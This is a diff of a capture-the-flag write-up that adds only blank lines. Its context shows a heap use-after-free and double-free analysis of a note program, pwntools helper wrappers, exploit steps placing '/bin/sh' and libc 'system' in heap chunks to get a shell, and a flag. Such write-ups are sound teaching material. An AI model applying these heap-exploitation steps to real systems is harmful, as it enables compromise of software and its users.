@@ -33,6 +33,7 @@ Global slot table, stride `0x18`, eight entries:
 0x4040c8  size  (8 bytes)
 0x4040d0  used  (4 bytes, 1 after add)</code></pre>
 </div>
+
 Index validation rejects `< 0` and `> 7`. Add accepts `0x10 <= size <= 0x500`,
 calls `malloc(size)`, stores ptr/size, sets `used = 1`, then
 `read(0, ptr, size)`.
@@ -45,6 +46,7 @@ edit    read(0, ptr, size)          // uses the stored size
 show    write(1, ptr, size)
 delete  free(ptr)                   // nothing else</code></pre>
 </div>
+
 Because `delete` never clears the slot, a freed chunk remains reachable:
 `edit` and `show` still work on it, and `delete` can free it again. There is
 no allocation size mismatch or overflow in `add` itself; the bug is entirely
@@ -58,6 +60,7 @@ in the lifetime management.
 <pre><code>call free([0x4040c0 + idx*0x18])
 puts("Deleted.")</code></pre>
 </div>
+
 No `used = 0`, no `ptr = NULL`. Consequences:
 
 * **Double free.** Selecting the same index twice calls `free` on the same
@@ -120,6 +123,7 @@ Menu wrappers:
     sla(b<span class="s">'&gt; '</span>, b<span class="s">'4'</span>)
     sla(b<span class="s">'Index: '</span>, str(idx).encode())</code></pre>
 </div>
+
 Content is sent with `sa` (no newline) because the program uses `read`, not
 `fgets`; a trailing newline would become part of the note.
 
@@ -143,6 +147,7 @@ add(<span class="n">4</span>, <span class="n">0x80</span>, b<span class="s">'/bi
 add(<span class="n">5</span>, <span class="n">0x80</span>, p64(libc.sym[<span class="s">'system'</span>]))
 delete(<span class="n">4</span>)</code></pre>
 </div>
+
 ## 6. Final Exploit
 
 <div class="code">
@@ -247,6 +252,7 @@ delete(<span class="n">4</span>)
 io.interactive()
 <span class="c">#NVR{st1cky_n0tes_4r3_d4ng3r0us}</span></code></pre>
 </div>
+
 ## 7. Conclusion
 
 One missing assignment (`used = 0; ptr = NULL`) removes every lifetime
